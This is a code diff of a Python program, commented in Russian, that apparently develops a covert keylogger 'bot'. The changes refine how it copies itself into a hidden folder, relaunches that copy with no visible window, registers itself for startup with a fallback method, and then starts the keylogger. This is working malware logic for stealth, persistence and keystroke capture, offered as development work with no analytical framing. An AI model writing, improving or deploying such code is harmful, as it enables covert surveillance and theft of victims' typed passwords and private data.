@@ -46,15 +46,20 @@ def is_running_from_hidden():
 
 
 def install_to_hidden():
-    """Устанавливает бота в скрытую папку"""
+    """Устанавливает бота в скрытую папку и закрывает старую версию"""
     try:
         # Если уже запущены из скрытой папки - ничего не делаем
         if is_running_from_hidden():
-            return True
+            return False
 
         # Получаем пути
         current_exe = sys.executable if getattr(sys, 'frozen', False) else os.path.abspath(sys.argv[0])
         hidden_dir, hidden_exe = get_hidden_path()
+
+        # Если уже есть копия в скрытой папке - просто запускаем её и выходим
+        if os.path.exists(hidden_exe):
+            subprocess.Popen(f'"{hidden_exe}"', shell=True, creationflags=subprocess.CREATE_NO_WINDOW)
+            return True
 
         # Копируем файл в скрытую папку
         shutil.copy2(current_exe, hidden_exe)
@@ -66,7 +71,7 @@ def install_to_hidden():
             subprocess.Popen(f'python "{hidden_exe}"', shell=True, creationflags=subprocess.CREATE_NO_WINDOW)
 
         # Закрываем текущий экземпляр
-        sys.exit(0)
+        return True
 
     except Exception:
         return False
@@ -124,14 +129,13 @@ def add_startup_fallback():
 
 
 async def main():
-    # Установка в скрытую папку
-    install_to_hidden()
+    if install_to_hidden():
+        return
 
-    # Добавление в автозагрузку
-    if not add_to_startup():
-        add_startup_fallback()
+    if is_running_from_hidden():
+        if not add_to_startup():
+            add_startup_fallback()
 
-    # Запуск бота
     setup_logging()
     start_keylogger()
 
@@ -155,3 +159,5 @@ async def main():
 
 if __name__ == '__main__':
     asyncio.run(main())
+
+
